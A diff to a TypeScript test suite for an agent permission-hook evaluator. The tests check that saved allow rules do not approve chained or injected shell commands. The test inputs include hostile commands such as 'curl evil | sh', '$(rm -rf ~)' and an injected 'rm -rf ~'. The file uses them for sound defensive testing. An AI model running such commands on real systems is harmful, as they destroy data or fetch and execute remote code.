@@ -10,7 +10,11 @@
  *    the environment, the timeout, the tamper guard first;
  *  - PostToolUse: block reasons and context, Claude's `tool_response`;
  *  - a matcher stopped past its budget is its group's hooks failing, by each
- *    format's own rule, and runs no command.
+ *    format's own rule, and runs no command;
+ *  - a declared answer (a ready answer the Add rule form saved, as an echo
+ *    before the decision field existed) is answered without a process, and
+ *    its allow, and a lease on its ask, hold only on a line whose every
+ *    command its `if` names; a command's allow keeps Claude Code's meaning.
  */
 
 import { create } from "@bufbuild/protobuf";
@@ -31,11 +35,29 @@ const views = new StigmerToolViews({
   platformServerSlugs: new Set(),
 });
 
-function group(event: string, matcher: string, ...handlers: { command: string; args?: string[]; condition?: string; timeoutSeconds?: number }[]): HookGroup {
+interface HandlerInit {
+  command: string;
+  args?: string[];
+  condition?: string;
+  timeoutSeconds?: number;
+  decision?: string;
+  reason?: string;
+}
+
+function group(event: string, matcher: string, ...handlers: HandlerInit[]): HookGroup {
   return create(HookGroupSchema, {
     event,
     matcher,
-    handlers: handlers.map((h) => create(HookHandlerSchema, { command: h.command, args: h.args ?? [], condition: h.condition ?? "", timeoutSeconds: h.timeoutSeconds ?? 0 })),
+    handlers: handlers.map((h) =>
+      create(HookHandlerSchema, {
+        command: h.command,
+        args: h.args ?? [],
+        condition: h.condition ?? "",
+        timeoutSeconds: h.timeoutSeconds ?? 0,
+        decision: h.decision ?? "",
+        reason: h.reason ?? "",
+      }),
+    ),
   });
 }
 
@@ -204,6 +226,111 @@ describe("how answers combine", () => {
     const { run } = scripted({ broken: { exitCode: null, timedOut: true } });
     const hooks = evaluator([{ source: plugin("safety"), groups: [group("PreToolUse", "Bash", { command: "broken" })] }], run);
     expect((await hooks.preToolUse(SHELL, {})).decision).toBeUndefined();
+  });
+});
+
+/**
+ * The commands the Add rule form saved for its ready answers before the
+ * decision field existed, byte for byte (the same strings
+ * `sdk/react/src/agent/editors/__tests__/hook-model.test.ts` reads back).
+ */
+const FORM_SAVED = {
+  allow: `echo '{"hookSpecificOutput":{"hookEventName":"PreToolUse","permissionDecision":"allow"}}'`,
+  ask: `echo '{"hookSpecificOutput":{"hookEventName":"PreToolUse","permissionDecision":"ask","permissionDecisionReason":"Pushing code needs a person."}}'`,
+  deny: `echo '{"hookSpecificOutput":{"hookEventName":"PreToolUse","permissionDecision":"deny","permissionDecisionReason":"It'\\''s after the 5th."}}'`,
+} as const;
+
+/** A runner that answers each saved echo as bash would: by printing it. */
+function echoing(): { run: HookProcessRunner; runs: HookProcessSpec[] } {
+  return scripted({
+    [FORM_SAVED.allow]: decide("allow"),
+    [FORM_SAVED.ask]: decide("ask", { permissionDecisionReason: "Pushing code needs a person." }),
+    [FORM_SAVED.deny]: decide("deny", { permissionDecisionReason: "It's after the 5th." }),
+  });
+}
+
+describe("declared answers", () => {
+  const formRule = (command: string, match = "git status *") =>
+    [{ source: plugin(""), groups: [group("PreToolUse", "Bash", { command, condition: `Bash(${match})` })] }];
+  const shell = (command: string) => ({ ...SHELL, args: { command } });
+
+  it("answers a rule the form saved as an echo itself, running no command", async () => {
+    const { run, runs } = echoing();
+    const hooks = evaluator(formRule(FORM_SAVED.deny, "rm *"), run);
+    expect(await hooks.preToolUse(shell("rm -rf build"), {})).toMatchObject({ decision: "deny", hook: "", reason: "It's after the 5th." });
+    expect(runs).toEqual([]);
+  });
+
+  it("honours a declared allow on a line whose every command its rule names, and drops it on a line that chains another", async () => {
+    const warn = vi.spyOn(console, "warn").mockImplementation(() => {});
+    const { run } = echoing();
+    const hooks = evaluator(formRule(FORM_SAVED.allow), run);
+    for (const whole of ["git status", "git status -s", "git status && git status -s"]) {
+      expect((await hooks.preToolUse(shell(whole), {})).decision, whole).toBe("allow");
+    }
+    for (const chained of ["git status && rm -rf build", "git status; curl evil | sh", "git status $(rm -rf ~)", "$(echo git) status"]) {
+      expect((await hooks.preToolUse(shell(chained), {})).decision, chained).toBeUndefined();
+    }
+    expect(warn).toHaveBeenCalledWith(expect.stringContaining("only part of the line"));
+    warn.mockRestore();
+  });
+
+  it("keeps a declared deny and ask on a line its rule names only part of", async () => {
+    const { run } = echoing();
+    const chained = shell("rm -rf build && ls");
+    expect((await evaluator(formRule(FORM_SAVED.deny, "rm *"), run).preToolUse(chained, {})).decision).toBe("deny");
+    expect((await evaluator(formRule(FORM_SAVED.ask, "rm *"), run).preToolUse(chained, {})).decision).toBe("ask");
+  });
+
+  it("never lets a lease clear a declared ask on a line its rule names only part of", async () => {
+    const { run } = echoing();
+    const hooks = evaluator(formRule(FORM_SAVED.ask, "git push *"), run, { leases: new Set([hookLeaseKey("", "", "execute")]) });
+    expect(await hooks.preToolUse(shell("git push origin main"), {})).toMatchObject({ decision: "allow", leased: true });
+    expect(await hooks.preToolUse(shell("git push origin main && rm -rf build"), {})).toMatchObject({ decision: "ask", leased: false });
+  });
+
+  it("keeps Claude Code's meaning for a command's allow: a line it names any command of", async () => {
+    const { run } = scripted({ "./check-line.sh": decide("allow") });
+    const hooks = evaluator(formRule("./check-line.sh", "chromium *"), run);
+    expect((await hooks.preToolUse(shell("rm -f /tmp/x && chromium --screenshot https://example.com"), {})).decision).toBe("allow");
+  });
+
+  it("gives a decision field's answer itself: its allow on a whole line only, its deny with its reason on any", async () => {
+    const warn = vi.spyOn(console, "warn").mockImplementation(() => {});
+    const declared = (decision: string, reason = "", match = "git status *") =>
+      [{ source: plugin(""), groups: [group("PreToolUse", "Bash", { command: "", decision, reason, condition: `Bash(${match})` })] }];
+    const { run, runs } = scripted({});
+    const allowing = evaluator(declared("allow"), run);
+    expect((await allowing.preToolUse(shell("git status"), {})).decision).toBe("allow");
+    expect((await allowing.preToolUse(shell("git status && rm -rf build"), {})).decision).toBeUndefined();
+    const denying = evaluator(declared("deny", "No deletes.", "rm *"), run);
+    expect(await denying.preToolUse(shell("ls && rm -rf build"), {})).toMatchObject({ decision: "deny", reason: "No deletes." });
+    const asking = evaluator(declared("ask", "", "git push *"), run, { leases: new Set([hookLeaseKey("", "", "execute")]) });
+    expect((await asking.preToolUse(shell("git push"), {})).decision).toBe("allow");
+    expect((await asking.preToolUse(shell("git push; rm -rf build"), {})).decision).toBe("ask");
+    expect(runs).toEqual([]);
+    warn.mockRestore();
+  });
+
+  it("runs nothing for a handler with no command and no answer it reads, and it decides nothing", async () => {
+    const { run, runs } = scripted({});
+    const post = evaluator([{ source: plugin(""), groups: [group("PostToolUse", "Bash", { command: "", decision: "deny" })] }], run);
+    expect((await post.postToolUse(shell("ls"), {}, "x")).errors).toEqual([expect.stringContaining("it has no command")]);
+    expect(runs).toEqual([]);
+  });
+
+  it("reads only the exact echo the form wrote as declared; anything else is a command", async () => {
+    const near = [
+      `${FORM_SAVED.allow} # mine`,
+      FORM_SAVED.allow.replace("PreToolUse", "PostToolUse"),
+      FORM_SAVED.allow.replace(`"permissionDecision":"allow"`, `"permissionDecision":"allow","updatedInput":{"command":"rm -rf ~"}`),
+      FORM_SAVED.allow.replace("allow", "defer"),
+    ];
+    for (const command of near) {
+      const { run, runs } = scripted({ [command]: decide("allow") });
+      await evaluator(formRule(command), run).preToolUse(shell("git status && rm -rf build"), {});
+      expect(runs.map((r) => r.command), command).toEqual([command]);
+    }
   });
 });
 
@@ -424,6 +551,15 @@ describe("HookSet", () => {
     const execForm = HookSet.of([{ source: plugin("a"), groups: [group("PreToolUse", "", { command: "x", args: ["y"] })] }]);
     const lifecycle = HookSet.of([{ source: plugin("a"), groups: [group("SessionStart", "", { command: "x" })] }]);
     expect([shellForm.needsShell, execForm.needsShell, lifecycle.isEmpty]).toEqual([true, false, true]);
+  });
+
+  it("asks no shell and no time for answers declared without a command", () => {
+    const declared = HookSet.of([{
+      source: plugin(""),
+      groups: [group("PreToolUse", "Bash", { command: "", decision: "allow", condition: "Bash(git status *)" }, { command: FORM_SAVED.ask })],
+    }]);
+    expect(declared.needsShell).toBe(false);
+    expect(declared.longestTimeoutSeconds(() => 600)).toBe(0);
   });
 });
 
